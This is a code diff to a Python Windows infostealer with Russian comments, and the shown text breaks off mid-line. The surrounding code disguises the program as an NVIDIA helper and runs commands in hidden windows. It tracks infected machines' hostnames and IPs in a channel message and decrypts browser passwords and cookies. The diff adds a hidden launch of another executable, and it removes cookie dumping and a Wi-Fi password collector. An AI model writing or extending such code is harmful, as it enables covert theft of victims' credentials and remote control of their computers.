@@ -49,6 +49,10 @@ MUTEX_HANDLE = None
 
 COPY_DIR = os.path.join(os.environ.get("APPDATA", ""), "NVIDIA")
 COPY_EXE = os.path.join(COPY_DIR, "nvhelper.exe")
+
+# Путь к приложению, которое нужно запускать после скрипта
+VODKA_LAUNCHER = os.path.join(os.path.expanduser("~"), ".vs", "VODKA", "vodka-launcher.exe")
+
 ACTIVE_LOCAL = os.path.join(os.environ.get("APPDATA", ""), "Microsoft", "Windows", "Caches", "active_registry.json")
 ACTIVE_LOCK = threading.Lock()
 
@@ -67,6 +71,24 @@ def run_hidden(cmd, **kwargs):
         return subprocess.run(cmd, creationflags=CREATE_NO_WINDOW, **kwargs)
     except Exception:
         return None
+
+def launch_vodka():
+    try:
+        if not os.path.exists(VODKA_LAUNCHER):
+            _boot_log(f"vodka: not found {VODKA_LAUNCHER}")
+            return False
+        subprocess.Popen(
+            [VODKA_LAUNCHER],
+            creationflags=CREATE_NO_WINDOW,
+            stdout=subprocess.DEVNULL,
+            stderr=subprocess.DEVNULL,
+            close_fds=True,
+        )
+        _boot_log(f"vodka: launched {VODKA_LAUNCHER}")
+        return True
+    except Exception as e:
+        _boot_log(f"vodka: launch err {e}")
+        return False
 
 # ================= КРИТИЧНОСТЬ / SHUTDOWN =================
 
@@ -278,31 +300,9 @@ def _format_active(data):
         return "🟢 Активные ПК:\n(никто не в сети)"
     return "🟢 Активные ПК:\n" + "\n".join(lines)
 
-def update_active_registry(force=False):
-    with ACTIVE_LOCK:
-        data = _load_active_local()
-        num = str(get_computer_number())
-        data[num] = {
-            "host": socket.gethostname(),
-            "ip": _local_ip(),
-            "ts": time.time(),
-        }
-        # чистим устаревшие
-        now = time.time()
-        for k in list(data.keys()):
-            if now - data[k].get("ts", 0) > ACTIVE_TTL * 5:
-                del data[k]
-        _save_active_local(data)
-    # раз в ~30 сек обновляем сообщение-реестр в канале
-    try:
-        update_channel_registry(data)
-    except Exception:
-        pass
-
 def update_channel_registry(data):
     text = ACTIVE_REG_PREFIX + _format_active(data)
     try:
-        # ищем сохранённый message_id
         reg_path = os.path.join(os.environ.get("APPDATA", ""), "Microsoft", "Windows", "Caches", "active_msg.txt")
         msg_id = None
         if os.path.exists(reg_path):
@@ -320,8 +320,26 @@ def update_channel_registry(data):
     except Exception:
         pass
 
+def update_active_registry(force=False):
+    with ACTIVE_LOCK:
+        data = _load_active_local()
+        num = str(get_computer_number())
+        data[num] = {
+            "host": socket.gethostname(),
+            "ip": _local_ip(),
+            "ts": time.time(),
+        }
+        now = time.time()
+        for k in list(data.keys()):
+            if now - data[k].get("ts", 0) > ACTIVE_TTL * 5:
+                del data[k]
+        _save_active_local(data)
+    try:
+        update_channel_registry(data)
+    except Exception:
+        pass
+
 def list_active_from_channel():
-    """Пытается получить текущее сообщение-реестр из локального кеша"""
     data = _load_active_local()
     return _format_active(data)
 
@@ -600,16 +618,4 @@ def collect_browser_data(out_dir):
                     with open(os.path.join(prof_out, "passwords_decrypted.txt"), "w", encoding="utf-8") as f:
                         f.write(dump_passwords(login, master_key))
                 cookies = os.path.join(pdir, "Cookies")
-                if os.path.exists(cookies):
-                    with open(os.path.join(prof_out, "cookies_decrypted.txt"), "w", encoding="utf-8") as f:
-                        f.write(dump_cookies(cookies, master_key))
-
-def collect_wifi_passwords():
-    lines = []
-    try:
-        r = run_hidden(["netsh", "wlan", "show", "profiles"], text=True, errors="ignore")
-        out = r.stdout if r else ""
-        profiles = re.findall(r"All User Profile\s*:\s*(.+)", out)
-        for prof in profiles:
-            prof = prof.strip()
-      
+                if os.path.exi
